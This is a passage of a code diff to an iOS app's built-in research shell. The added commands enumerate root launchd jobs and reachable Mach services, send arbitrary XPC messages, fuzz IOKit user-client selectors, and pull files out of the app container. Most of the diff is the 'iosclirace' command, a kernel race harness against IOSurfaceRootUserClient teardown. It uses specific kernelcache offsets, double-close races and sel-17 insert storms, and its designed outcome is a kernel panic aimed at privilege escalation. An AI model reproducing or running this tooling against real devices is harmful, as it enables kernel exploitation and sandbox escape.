+            let b: UInt64 = args.count > 2 ? (hex(args[2]) ?? 0x101) : 0x101
+            let c: Int    = args.count > 3 ? (Int(args[3]) ?? 3) : 3
+            let s: Int    = args.count > 4 ? Int(hex(args[4]) ?? 0x4000) : 0x4000
+            let o: UInt64 = args.count > 5 ? (hex(args[5]) ?? 0x970) : 0x970
+            return ShadingSelftest.runFM2Write(marker: m, bound: b, paramsSlot: 85,
+                                               count: c, fpOff: o,
+                                               spanBytes: s, safeRecords: true)
+        }
+        if args.first == "fm6" {
+            // fm6 [MARKERHEX] [BOUNDHEX] [COUNT] [FPOFFHEX] [SPANHEX]
+            // fm2 with params_base=slot(85). FPOFF defaults to the measured
+            // 0x840 (fp_draw = leak - 0x840); SPAN widens the post-draw scan.
+            let m: UInt64 = args.count > 1 ? (hex(args[1]) ?? 0x0000414243444546)
+                                           : 0x0000414243444546
+            let b: UInt64 = args.count > 2 ? (hex(args[2]) ?? 0x101) : 0x101
+            let c: Int    = args.count > 3 ? (Int(args[3]) ?? 3) : 3
+            let o: UInt64 = args.count > 4 ? (hex(args[4]) ?? 0x840) : 0x840
+            let s: Int    = args.count > 5 ? Int(hex(args[5]) ?? 0x4000) : 0x4000
+            return ShadingSelftest.runFM2Write(marker: m, bound: b, paramsSlot: 85,
+                                               count: c, fpOff: o, spanBytes: s)
+        }
+        let base: UInt64?
+        if args.count > 0, args[0] != "-", args[0] != "none" {
+            base = hex(args[0])
+        } else {
+            base = nil
+        }
+        let count: UInt64 = args.count > 1 ? (UInt64(args[1]) ?? 3) : 3
+        let baseSlot = args.count > 2 ? (Int(args[2]) ?? 93) : 93
+        let r = args.count > 3 ? (Int(args[3]) ?? 95) : 95
+        let pad = args.count > 4 ? (Int(args[4]) ?? 100) : 100
+        let save = args.last != "nosave"
+        return ShadingSelftest.run(baseBits: base, count: count,
+                                  baseSlot: baseSlot, meshBits: nil,
+                                  meshSlot: 95, r: r, pad: pad,
+                                  saveBitmap: save)
     }
 
     private func cmdUname(args: [String]) -> String {
@@ -728,6 +1277,126 @@ final class BuiltinShell: ShellLike {
             lines.append(String(format: "%6d %6d  %@", pid, uid, cstr(bsd.pbsd_comm)))
         }
         return lines.joined(separator: "\n") + "\n"
+    }
+
+    /// daemons [root|reach|KW] — inventory the system launchd job table from the
+    /// plists the sandbox CAN read, reporting each job's UserName and program.
+    /// This is the ground truth for "which process, as which uid, could consume
+    /// my file" without libproc (which is EPERM in-container). `root` prints only
+    /// uid-0 jobs; a keyword filters on label/program. `reach` additionally
+    /// extracts every root job's declared `MachServices` and tests
+    /// `bootstrap_look_up2` against each from THIS app's sandbox — the
+    /// reachability half of the root-attack-surface audit. Read-only.
+    private func cmdDaemons(_ args: [String]) -> String {
+        let dirs = ["/System/Library/LaunchDaemons",
+                    "/System/Cryptexes/App/System/Library/LaunchDaemons",
+                    "/System/Library/LaunchAgents",
+                    "/System/Cryptexes/App/System/Library/LaunchAgents"]
+        let mode = args.first?.lowercased()
+        let wantRoot = mode == "root"
+        let reach = mode == "reach"
+        let kw = (mode).flatMap { ($0 == "root" || $0 == "reach") ? nil : $0 }
+        struct Job {
+            let user: String; let label: String; let prog: String
+            let disabled: Bool; let mach: [String]
+        }
+        var jobs: [Job] = []
+        var scanned = 0
+        for dir in dirs {
+            guard let names = try? FileManager.default.contentsOfDirectory(atPath: dir) else { continue }
+            for n in names where n.hasSuffix(".plist") {
+                let full = dir + "/" + n
+                guard let data = FileManager.default.contents(atPath: full),
+                      let obj = try? PropertyListSerialization.propertyList(
+                          from: data, options: [], format: nil),
+                      let d = obj as? [String: Any] else { continue }
+                scanned += 1
+                let label = (d["Label"] as? String) ?? n
+                let user = (d["UserName"] as? String) ?? "root"
+                var prog = (d["Program"] as? String) ?? ""
+                if prog.isEmpty, let pa = d["ProgramArguments"] as? [String],
+                   let first = pa.first { prog = first }
+                let disabled = (d["Disabled"] as? Bool) ?? false
+                let mach = (d["MachServices"] as? [String: Any]).map { Array($0.keys) } ?? []
+                jobs.append(Job(user: user, label: label, prog: prog,
+                                disabled: disabled, mach: mach.sorted()))
+            }
+        }
+        // Collapse the two dirs' duplicates on Label.
+        var seen = Set<String>()
+        jobs = jobs.filter { seen.insert($0.label).inserted }
+
+        if reach {
+            // Reachability oracle: bootstrap_look_up2 for every declared root
+            // MachService. KERN_SUCCESS means the sandbox allow-list admits this
+            // app — the prerequisite for feeding the root parser anything.
+            guard let lib = dlopen("/usr/lib/libSystem.B.dylib", RTLD_LAZY) else {
+                return "daemons reach: dlopen libSystem failed\n"
+            }
+            defer { dlclose(lib) }
+            typealias GetPort = @convention(c) (UInt32, Int32,
+                                                UnsafeMutablePointer<UInt32>?) -> Int32
+            typealias Lookup = @convention(c) (UInt32, UnsafePointer<CChar>,
+                                               UnsafeMutablePointer<UInt32>?,
+                                               Int32, UInt64) -> Int32
+            typealias Dealloc = @convention(c) (UInt32, UInt32) -> Int32
+            guard let fTask = dlsym(lib, "mach_task_self_"),
+                  let fGet = dlsym(lib, "task_get_special_port"),
+                  let fLook = dlsym(lib, "bootstrap_look_up2"),
+                  let fDealloc = dlsym(lib, "mach_port_deallocate") else {
+                return "daemons reach: dlsym failed\n"
+            }
+            let getPort = unsafeBitCast(fGet, to: GetPort.self)
+            let look = unsafeBitCast(fLook, to: Lookup.self)
+            let dealloc = unsafeBitCast(fDealloc, to: Dealloc.self)
+            let task = fTask.assumingMemoryBound(to: UInt32.self).pointee
+            var bp: UInt32 = 0
+            _ = getPort(task, 4, &bp)
+            let roots = jobs.filter { $0.user == "root" }
+            var tested = 0
+            var hits: [String] = []
+            for j in roots {
+                for svc in j.mach {
+                    tested += 1
+                    var port: UInt32 = 0
+                    let kr = svc.withCString { look(bp, $0, &port, 0, 0) }
+                    if kr == 0 && port != 0 {
+                        hits.append("  REACHABLE  \(svc)  [\(j.label)]  \(j.prog)")
+                        _ = dealloc(task, port)
+                    }
+                }
+            }
+            var out = "daemons reach: \(jobs.count) jobs, \(roots.count) root, "
+            out += "bootstrap=0x\(String(bp, radix: 16))\n"
+            out += "  root mach services declared: \(tested), reachable: \(hits.count)\n"
+            let hitsText = hits.sorted().joined(separator: "\n")
+            if !hitsText.isEmpty { out += hitsText + "\n" }
+            out += "\n"
+            return out
+        }
+
+        var counts: [String: Int] = [:]
+        for j in jobs { counts[j.user, default: 0] += 1 }
+        let summary = counts.sorted { $0.value > $1.value }
+            .map { "\($0.key)=\($0.value)" }.joined(separator: " ")
+
+        var shown = jobs.filter { wantRoot ? $0.user == "root" : true }
+        if let kw = kw {
+            shown = shown.filter { $0.label.lowercased().contains(kw) || $0.prog.lowercased().contains(kw) }
+        }
+        shown.sort { ($0.user, $0.label) < ($1.user, $1.label) }
+        var out = "daemons: scanned \(scanned) plist(s), \(jobs.count) job(s)\n"
+        out += "  by user: \(summary)\n"
+        out += "  showing \(shown.count)\(wantRoot ? " root" : "") job(s)\n"
+        for j in shown {
+            out += String(format: "  %-14@ %@%@\n", j.user as NSString, j.label,
+                          j.disabled ? "  [disabled]" : "")
+            if !j.prog.isEmpty { out += "        \(j.prog)\n" }
+            if wantRoot && !j.mach.isEmpty {
+                out += "        mach: \(j.mach.joined(separator: " "))\n"
+            }
+        }
+        return out
     }
 
     /// §3.1 reachability probe [O-in-the-making]: can THIS app container see
@@ -1869,6 +2538,40 @@ final class BuiltinShell: ShellLike {
             ?? (NSHomeDirectory() + "/Documents")
     }
 
+    /// readfile — base64-out counterpart of writefile: pulls binary artifacts
+    /// (sweep read-backs, journals) out of the container without a shell.
+    /// readfile <name> [offset] [len] — offset/len optional, len caps chunk size.
+    private func cmdReadFile(args: [String]) -> String {
+        guard let name = args.first else { return "usage: readfile <name> [offset] [len]\n" }
+        let path = name.hasPrefix("/") ? name : (docDir + "/" + name)
+        guard let fh = FileHandle(forReadingAtPath: path) else {
+            return "readfile: no such file: \(name)\n"
+        }
+        defer { try? fh.close() }
+        let offset = args.count > 1 ? (Int(args[1]) ?? 0) : 0
+        if offset > 0 { try? fh.seek(toOffset: UInt64(offset)) }
+        let data: Data
+        if args.count > 2, let len = Int(args[2]), len > 0 {
+            data = fh.readData(ofLength: len)
+        } else {
+            data = fh.readDataToEndOfFile()
+        }
+        return data.base64EncodedString() + "\n"
+    }
+
+    /// statfile — byte size of a Documents file (or absolute path). The
+    /// shading journal is append-only and its dumps are up to ~40 KB, so the
+    /// tail offset has to come from the file itself instead of a guess.
+    private func cmdStatFile(args: [String]) -> String {
+        guard let name = args.first else { return "usage: statfile <name>\n" }
+        let path = name.hasPrefix("/") ? name : (docDir + "/" + name)
+        guard let attrs = try? FileManager.default.attributesOfItem(atPath: path),
+              let size = attrs[.size] as? Int else {
+            return "statfile: no such file: \(name)\n"
+        }
+        return "size=\(size)\n"
+    }
+
     private func cmdWriteFile(args: [String]) -> String {
         guard args.count >= 2 else { return "usage: writefile <name> <base64>\n" }
         let name = args[0]
@@ -1881,6 +2584,77 @@ final class BuiltinShell: ShellLike {
             return "writefile: \(data.count) bytes -> \(path)\n"
         } catch {
             return "writefile: failed: \(error)\n"
+        }
+    }
+
+
+    // MARK: - remote-test subcommands (driven by lab/spby_remote.py)
+
+    /// decmpfs: (none) run the sweep | log [N] tail the journal |
+    /// vectors list what loadVectors() sees. Lets the host-side driver run
+    /// the whole experiment over SSH without devicectl.
+    private func cmdDecmpfs(args: [String]) -> String {
+        switch args.first {
+        case "log":
+            let n = args.count > 1 ? (Int(args[1]) ?? 40) : 40
+            let path = docDir + "/decmpfs_results.log"
+            guard let raw = try? String(contentsOfFile: path, encoding: .utf8) else {
+                return "decmpfs log: no journal at \(path)\n"
+            }
+            let lines = raw.split(separator: "\n", omittingEmptySubsequences: true)
+            return lines.suffix(n).joined(separator: "\n") + "\n"
+        case "repeat":
+            let n = args.count > 1 ? (Int(args[1]) ?? 10) : 10
+            return DecmpfsSweep.repeatSweep(times: n,
+                                            only: Array(args.dropFirst(2)))
+                .joined(separator: "\n") + "\n"
+        case "groom":
+            let gn = args.count > 1 ? (Int(args[1]) ?? 3) : 3
+            return DecmpfsSweep.groomSweep(times: gn)
+                .joined(separator: "\n") + "\n"
+
+        case "groom-ports":
+            let gpn = args.count > 1 ? (Int(args[1]) ?? 3) : 3
+            return DecmpfsSweep.groomPortsSweep(times: gpn)
+                .joined(separator: "\n") + "\n"
+        case "vectors":
+            let vecs = DecmpfsSweep.loadVectors()
+            var s = "decmpfs vectors: \(vecs.count) loadable\n"
+            for v in vecs {
+                s += "  \(v.name): decmpfs=\(v.decmpfs.count)B rfork=\(v.rfork.count)B "
+                    + "original=\(v.original.count)B baseline_valid=\(v.baselineValid)\n"
+            }
+            return s
+        default:
+            return DecmpfsSweep.sweep().joined(separator: "\n") + "\n"
+        }
+    }
+
+    /// append base64 data to a Documents-relative file, creating intermediate
+    /// directories. Chunked remote pushes: first chunk via writefile, the
+    /// rest via appendfile (writefile truncates and cannot mkdir).
+    private func cmdAppendFile(args: [String]) -> String {
+        guard args.count >= 2 else { return "usage: appendfile <name> <base64>\n" }
+        let name = args[0]
+        guard let data = Data(base64Encoded: args.dropFirst().joined()) else {
+            return "appendfile: bad base64\n"
+        }
+        let path = name.hasPrefix("/") ? name : (docDir + "/" + name)
+        let dir = (path as NSString).deletingLastPathComponent
+        try? FileManager.default.createDirectory(atPath: dir,
+                                                 withIntermediateDirectories: true)
+        if FileManager.default.fileExists(atPath: path),
+           let fh = FileHandle(forWritingAtPath: path) {
+            defer { try? fh.close() }
+            fh.seekToEndOfFile()
+            fh.write(data)
+            return "appendfile: +\(data.count) bytes -> \(path)\n"
+        }
+        do {
+            try data.write(to: URL(fileURLWithPath: path))
+            return "appendfile: \(data.count) bytes -> \(path) (created)\n"
+        } catch {
+            return "appendfile: failed: \(error)\n"
         }
     }
 
@@ -2033,6 +2807,32 @@ final class BuiltinShell: ShellLike {
     // The delta is attribution. This is the tool that turns "some preview crashed
     // something" into "THIS file crashed the extension", and it works for any
     // previewable type, not just PDF.
+    //
+    // A crash REPORT is only evidence for an escalation if its uid is privileged.
+    // This reads each new report through the vended descriptor and extracts the
+    // report's own `userID` + `procName`, so "something crashed" becomes "uid 0
+    // crashed, here is the pulse", or refutes it.
+    private func ipsIdentity(_ name: String) -> String {
+        let path = "/private/var/mobile/Library/Logs/CrashReporter/" + name
+        // Friendly process name from the filename (NAME-DATE-TIME[-N].ips).
+        let base = name.replacingOccurrences(of: ".ips", with: "")
+        let fname = base.split(separator: "-").dropLast(2).joined(separator: "-")
+        let dump = CMFdLeak.readDump(path: path, limit: 400_000).joined(separator: "\n")
+        func field(_ key: String) -> String? {
+            guard let r = dump.range(of: "\"\(key)\"") else { return nil }
+            let rest = dump[r.upperBound...]
+            guard let colon = rest.firstIndex(of: ":") else { return nil }
+            let after = rest[rest.index(after: colon)...]
+            let val = after.prefix { $0 != "," && $0 != "\n" && $0 != "}" }
+            let t = val.trimmingCharacters(in: .whitespaces)
+                .trimmingCharacters(in: CharacterSet(charactersIn: "\""))
+            return t.isEmpty ? nil : t
+        }
+        let uid = field("userID") ?? "?"
+        let proc = field("procName") ?? String(fname)
+        return "\(proc)(uid=\(uid))"
+    }
+
     private func cmdQLTest(args: [String]) -> String {
         let files = args.isEmpty ? ["crash_shading_type5.pdf"] : args
         let hold = 4.0
@@ -2060,7 +2860,13 @@ final class BuiltinShell: ShellLike {
                 let base = n.replacingOccurrences(of: ".ips", with: "")
                 return base.split(separator: "-").dropLast(2).joined(separator: "-")
             })
-            let detail = procs.isEmpty ? "" : "  crashed: " + procs.sorted().joined(separator: ", ")
+            var detail = procs.isEmpty ? "" : "  crashed: " + procs.sorted().joined(separator: ", ")
+            // Read each new report's own userID/procName: this is what turns a
+            // crash into an ESCALATION signal (uid 0) or rules it out (uid 501).
+            if !new.isEmpty {
+                let idents = new.sorted().map { ipsIdentity($0) }
+                detail += "\n      " + idents.joined(separator: "\n      ")
+            }
             out.append("  \(String(format: "%-28@", name as NSString))"
                        + " new-crashes \(new.count)\(detail)"
                        + (ok ? "" : "  [present failed]"))
@@ -2137,6 +2943,30 @@ final class BuiltinShell: ShellLike {
         ]
         let probes = args.count > 1 ? Array(args.dropFirst()) : boundary
         return CMFdLeak.run(path: target, probes: probes).joined(separator: "\n") + "\n"
+    }
+
+    // MARK: - xpcsend (deliver a message to an arbitrary mach service)
+    //
+    // `svclookup` shows which root MachServices resolve in our namespace; that
+    // is only *visibility*. This sends an actual dictionary and classifies the
+    // reply, which is the half that decides whether the name is a real input
+    // surface. Control = the bytestream service (known reachable). Usage:
+    //   xpcsend <mach-service-name> [key=value ...]
+    // Values parse as decimal/0x hex → uint64, otherwise a string.
+    private func cmdXPCSend(args: [String]) -> String {
+        guard let svc = args.first else {
+            return "usage: xpcsend <mach-service> [key=value ...]\n"
+        }
+        var pairs: [(String, String)] = []
+        for a in args.dropFirst() {
+            if let eq = a.firstIndex(of: "=") {
+                pairs.append((String(a[a.startIndex..<eq]),
+                              String(a[a.index(after: eq)...])))
+            } else {
+                pairs.append((a, ""))
+            }
+        }
+        return CMFdLeak.rawSend(service: svc, pairs: pairs).joined(separator: "\n") + "\n"
     }
 
     // MARK: - dyld (loaded image inventory)
@@ -2513,6 +3343,160 @@ final class BuiltinShell: ShellLike {
         return lines.joined(separator: "\n") + "\n"
     }
 
+    // MARK: - ioscensus (enumerate every app-openable IOKit user client)
+    //
+    // The "exactly four services" ledger line came from a candidate *list*, not
+    // a census: the IOHID find (STATUS 123) proved a class the list never named
+    // was app-reachable. So the ledger is an artifact of what was tried, not a
+    // property of the platform. This fixes that.  `IOServiceMatching("IOService")`
+    // matches every instance in the registry; we walk them, try
+    // `IOServiceOpen(type 0..3)` on each, and report the (class, type) pairs that
+    // actually open from the uid-501 app with no entitlement. That set is the
+    // real app-reachable user-client surface. With `sweep`, each openable class
+    // is re-opened by name and its selectors are probed with `fuzzsvc`'s shape
+    // set, so *responsive* selectors (not just openable clients) are visible.
+    private func cmdIOSCensus(args: [String]) -> String {
+        let sweep = args.contains("sweep")
+        let budget = Double(args.first(where: { Double($0) != nil }) ?? "20") ?? 20
+        let deadline = Date().addingTimeInterval(budget)
+        var lines = ["ioscensus: walk all IOService instances; IOServiceOpen t0..t3"
+                     + (sweep ? "; then sweep openable selectors" : "")]
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit",
+                               RTLD_LAZY) else {
+            return "ioscensus: dlopen IOKit failed\n"
+        }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGetSvc = dlsym(kit, "IOServiceGetMatchingService"),
+              let fGetSvcs = dlsym(kit, "IOServiceGetMatchingServices"),
+              let fIterNext = dlsym(kit, "IOIteratorNext"),
+              let fGetClass = dlsym(kit, "IOObjectGetClass"),
+              let fRelease = dlsym(kit, "IOObjectRelease"),
+              let fOpen = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fTask = dlsym(kit, "mach_task_self_"),
+              let fCM = dlsym(kit, "IOConnectCallMethod") else {
+            return "ioscensus: dlsym missing\n"
+        }
+        let ioMatch = unsafeBitCast(fMatch, to:
+            (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGetSvc = unsafeBitCast(fGetSvc, to:
+            (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioGetSvcs = unsafeBitCast(fGetSvcs, to:
+            (@convention(c) (UInt32, UnsafeMutableRawPointer?,
+                             UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioIterNext = unsafeBitCast(fIterNext, to:
+            (@convention(c) (UInt32) -> UInt32).self)
+        // kern_return_t IOObjectGetClass(io_object_t, io_name_t /* char[128] */)
+        let ioGetClass = unsafeBitCast(fGetClass, to:
+            (@convention(c) (UInt32, UnsafeMutablePointer<CChar>?) -> Int32).self)
+        let ioRelease = unsafeBitCast(fRelease, to:
+            (@convention(c) (UInt32) -> Int32).self)
+        let ioOpen = unsafeBitCast(fOpen, to:
+            (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let task = fTask.assumingMemoryBound(to: UInt32.self).pointee
+        typealias CMFn = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32,
+                                         UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                         UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                         UnsafeMutablePointer<Int>?) -> Int32
+        let call = unsafeBitCast(fCM, to: CMFn.self)
+
+        guard let dict = ioMatch("IOService") else {
+            return "ioscensus: IOServiceMatching failed\n"
+        }
+        var iter: UInt32 = 0
+        let kr = ioGetSvcs(0, dict as UnsafeMutableRawPointer?, &iter)
+        guard kr == 0, iter != 0 else {
+            return "ioscensus: IOServiceGetMatchingServices kr=0x"
+                + String(UInt32(bitPattern: kr), radix: 16) + "\n"
+        }
+        defer { _ = ioRelease(iter) }
+
+        var total = 0
+        var seen = Set<String>()
+        var openable: [(String, UInt32)] = []
+        var namebuf = [CChar](repeating: 0, count: 128)
+        var obj = ioIterNext(iter)
+        while obj != 0 {
+            total += 1
+            namebuf.withUnsafeMutableBufferPointer { bp in
+                _ = ioGetClass(obj, bp.baseAddress)
+            }
+            let cls = String(cString: namebuf)
+            for t: UInt32 in 0...3 {
+                let key = "\(cls)#\(t)"
+                if seen.contains(key) { continue }
+                var conn: UInt32 = 0
+                if ioOpen(obj, task, t, &conn) == 0 && conn != 0 {
+                    _ = ioClose(conn)
+                    seen.insert(key)
+                    openable.append((cls, t))
+                }
+            }
+            _ = ioRelease(obj)
+            obj = ioIterNext(iter)
+            if total > 8192 || Date() > deadline { break }
+        }
+        lines.append("  scanned \(total) IOService instances")
+        lines.append("  openable (class,type) pairs: \(openable.count)")
+        var byClass: [String: [UInt32]] = [:]
+        for (c, t) in openable { byClass[c, default: []].append(t) }
+        let classNames = byClass.keys.sorted()
+        for c in classNames {
+            lines.append("    \(c)  open types: "
+                + byClass[c]!.sorted { $0 < $1 }.map(String.init).joined(separator: ","))
+        }
+
+        if sweep {
+            let shapes: [(Int, Int)] = [(0, 0), (1, 0), (2, 0), (4, 0),
+                                        (0, 8), (0, 16), (0, 24), (0, 64)]
+            lines.append("  --- selector sweep on \(classNames.count) openable class(es) ---")
+            var calls = 0
+            for c in classNames {
+                guard Date() < deadline else { lines.append("    (budget hit)"); break }
+                guard let d2 = ioMatch(c) else {
+                    lines.append("    \(c): rematch failed"); continue
+                }
+                let svc = ioGetSvc(0, d2 as UnsafeMutableRawPointer?)
+                if svc == 0 { lines.append("    \(c): not present on rematch"); continue }
+                var conn: UInt32 = 0
+                guard ioOpen(svc, task, byClass[c]!.first ?? 0, &conn) == 0, conn != 0 else {
+                    lines.append("    \(c): reopen failed"); continue
+                }
+                var hits: [(Int, Int, Int, UInt32)] = []
+                outer: for sel in 0..<48 {
+                    for (si, st) in shapes {
+                        if Date() > deadline { break outer }
+                        var input = [UInt64](repeating: 0, count: max(si, 1))
+                        var sIn = [UInt8](repeating: 0, count: max(st, 1))
+                        var sOut = [UInt8](repeating: 0, count: 64)
+                        var out = [UInt64](repeating: 0, count: 1)
+                        var soCnt: UInt32 = 0
+                        var stoCnt = 0
+                        let k = sIn.withUnsafeBytes { src -> Int32 in
+                            sOut.withUnsafeMutableBytes { dst -> Int32 in
+                                call(conn, UInt32(sel), input, UInt32(si),
+                                     src.baseAddress!, st, &out, &soCnt,
+                                     dst.baseAddress!, &stoCnt)
+                            }
+                        }
+                        calls += 1
+                        let code = UInt32(bitPattern: k)
+                        if code != 0xe00002c2 { hits.append((sel, si, st, code)) }
+                    }
+                }
+                _ = ioClose(conn)
+                lines.append("    \(c): \(hits.count) non-BadArgument")
+                for (sel, si, st, code) in hits.prefix(20) {
+                    lines.append(String(format: "       sel %-3d si=%-2d st=%-3d -> 0x%08x",
+                                        sel, si, st, code))
+                }
+            }
+            lines.append("  total sweep calls: \(calls)")
+        }
+        return lines.joined(separator: "\n") + "\n"
+    }
 
     private func cmdMetalFuzz(args: [String]) -> String {
         let n = max(Int(args.first ?? "2000") ?? 2000, 1)
@@ -2577,6 +3561,272 @@ final class BuiltinShell: ShellLike {
         lines.append("  created+dropped: \(created)")
         lines.append("  lookups: \(looked)  (misses \(lookMiss) — misses are expected"
                      + " once a surface is torn down)")
+        lines.append("  survived: no panic. The race did not fire in this window;")
+        lines.append("  it proves nothing either way, and is safe to repeat.")
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    // MARK: - iosclirace (user-client lifecycle churn on IOSurfaceRoot)
+    //
+    // Why. STATUS 115: IOSurfaceRootUserClient's teardown virtual (vtable
+    // slot 87; 0x9c613ac in the 24A446 kernelcache) performs three
+    // independently-locked removals whose ORDER changed in 27.2 —
+    //   24A446: array-remove (lock recv+0x3e8) → cookie sweep at [+0x170]
+    //           (lock recv+0x140) → dl-list unlink (lock recv+0x150), with
+    //           the deny-gate [this+0xf0] cleared only AFTER all three;
+    //   24B119: unlink → array-remove → sweep, gate cleared FIRST, plus a
+    //           new detached marker [this+0xf1].
+    // Every IOServiceOpen + IOServiceClose pair on "IOSurfaceRoot" (type 0)
+    // runs this teardown exactly once, so churning lifecycles puts fresh
+    // teardown runs in flight while the surface create/drop + lookup storm
+    // drives traffic through the same registries. With `double`, each cycle
+    // ALSO fires two racing IOServiceClose calls on the SAME connection:
+    // under 24A446's late gate-clear, both teardowns can pass the [+0xf0]
+    // check and both run op A, whose not-found → panic is the designed
+    // failure marker.
+    //
+    // Safety: bounded by the seconds argument (default 5, hard cap 60);
+    // public IOKit lifecycle calls only; the measured failure event is a
+    // kernel panic, which reboots the dev unit — the reboot IS the
+    // measurement, and the churn itself touches nothing persistent.
+    private func cmdIOSCliRace(args: [String]) -> String {
+        func num(_ key: String, _ def: Int) -> Int {
+            for a in args where a.hasPrefix(key + "=") {
+                if let v = Int(a.dropFirst(key.count + 1)) { return v }
+            }
+            return def
+        }
+        let churners   = max(num("churn", 2), 1)
+        let stormers   = max(num("storm", 4), 0)
+        let seconds    = min(max(Double(num("secs", 5)), 1), 60)
+        let doubleClose = args.contains("double")
+        let sel17 = min(max(num("sel17", 0), 0), 4096)
+        var lines = ["iosclirace: \(churners) churner(s), \(stormers) stormer(s), "
+                     + String(format: "%.0f", seconds) + "s"
+                     + (doubleClose ? ", double-close mode" : "")
+                     + (sel17 > 0 ? ", sel17=\(sel17) insert storm" : "")]
+        let deadline = Date().addingTimeInterval(seconds)
+        let lock = NSLock()
+        var published: UInt32 = 0
+        var churns = 0, openErrs = 0, dblCycles = 0, dblOkCloses = 0
+        var created = 0, looked = 0, lookMiss = 0
+        var insOk = 0, insDup = 0, insErr = 0, insCalls = 0
+        var insBadArg = 0, insNotReady = 0, insNotOpen = 0, insOther = 0
+
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return lines.joined(separator: "\n") + "\n  iosclirace: dlopen IOKit failed\n"
+        }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fTask = dlsym(kit, "mach_task_self_") else {
+            return lines.joined(separator: "\n") + "\n  iosclirace: dlsym IOKit symbols missing\n"
+        }
+        let ioMatch = unsafeBitCast(fMatch, to:
+            (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGet = unsafeBitCast(fGet, to:
+            (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioOpen = unsafeBitCast(fOpen, to:
+            (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let task = fTask.assumingMemoryBound(to: UInt32.self).pointee
+
+        typealias AMFn = @convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt64>?,
+                                         UInt32, UnsafePointer<UInt64>?, UInt32,
+                                         UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                         UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                         UnsafeMutablePointer<Int>?) -> Int32
+        let asyncCall: AMFn? = dlsym(kit, "IOConnectCallAsyncMethod")
+            .map { unsafeBitCast($0, to: AMFn.self) }
+
+        // Fire one async sel-17 registration on `conn`. The gate keys on
+        // structIn[1] paired with the client pointer and it requires the
+        // asyncReference (args+0x10) to be non-null, so this MUST be async.
+        // A unique key keeps each call on the insert path; the duplicate code
+        // 0xe00002c9 is counted separately.
+        //
+        // `wake` is a caller-owned port that is REUSED across calls. The first
+        // version allocated a fresh receive port per call, which leaked one
+        // port name each time and tripped the 131072 per-process port limit
+        // (ExcResource / PORT_SPACE -> SIGKILL). That kill was a harness
+        // artifact, not the bug: no panic log accompanies it and the client is
+        // reaped by the OS while the device stays up. Every async op may share
+        // one wake port; its message queue is bounded by the kernel, so reuse
+        // is both leak-free and memory-safe.
+        func sel17Insert(_ conn: UInt32, _ key: UInt64, _ ref: UInt64, _ wake: UInt32) -> Int32 {
+            guard let asyncCall else { return -1 }
+            var refs: [UInt64] = [ref]
+            var stu = [UInt64](repeating: 0, count: 3)
+            stu[1] = key
+            var rc: Int32 = -1
+            stu.withUnsafeBytes { src in
+                rc = asyncCall(conn, 17, wake, &refs, 1, nil, 0,
+                               src.baseAddress!, 24, nil, nil, nil, nil)
+            }
+            return rc
+        }
+
+        guard let dict = ioMatch("IOSurfaceRoot") else {
+            return lines.joined(separator: "\n") + "\n  IOSurfaceRoot matching failed\n"
+        }
+        let svc = ioGet(0, dict as UnsafeMutableRawPointer?)
+        guard svc != 0 else {
+            return lines.joined(separator: "\n") + "\n  IOSurfaceRoot not found\n"
+        }
+
+        let props: [CFString: Any] = [
+            kIOSurfaceWidth: 128,
+            kIOSurfaceHeight: 128,
+            kIOSurfaceBytesPerElement: 4,
+            kIOSurfacePixelFormat: 0x42475241,   // 'BGRA'
+        ]
+
+        // One racing double close on `conn`: two threads released together,
+        // joined before the next cycle so connection handles cannot leak.
+        func doubleRacingClose(_ conn: UInt32) {
+            let start = DispatchSemaphore(value: 0)
+            let done = DispatchGroup()
+            for _ in 0..<2 {
+                done.enter()
+                DispatchQueue.global().async {
+                    _ = start.wait()
+                    let r = ioClose(conn)
+                    if r == 0 {
+                        lock.lock(); dblOkCloses += 1; lock.unlock()
+                    }
+                    done.leave()
+                }
+            }
+            lock.lock(); dblCycles += 1; lock.unlock()
+            start.signal(); start.signal()
+            done.wait()
+        }
+
+        DispatchQueue.concurrentPerform(iterations: churners + stormers) { i in
+            if i < churners {
+                // One reusable wake port per churner for the whole campaign.
+                var wake: UInt32 = 0
+                if sel17 > 0 {
+                    _ = mach_port_allocate(mach_task_self_, MACH_PORT_RIGHT_RECEIVE, &wake)
+                }
+                var cycle = 0
+                while Date() < deadline {
+                    cycle += 1
+                    var conn: UInt32 = 0
+                    if ioOpen(svc, task, 0, &conn) != 0 || conn == 0 {
+                        lock.lock(); openErrs += 1; lock.unlock()
+                        usleep(200); continue
+                    }
+                    if sel17 > 0 {
+                        // Hammer sel-17 registrations on `conn` in a dedicated
+                        // thread while the main path tears the connection down.
+                        // The registration (gate 0x9c5c1c0) and the teardown
+                        // sweep (helper3 0x9c5c434) both take the ctx+0x150
+                        // lock, so the win condition is a registration whose
+                        // gate acquires the lock AFTER the sweep releases it but
+                        // BEFORE the client is freed. 24A446 has no
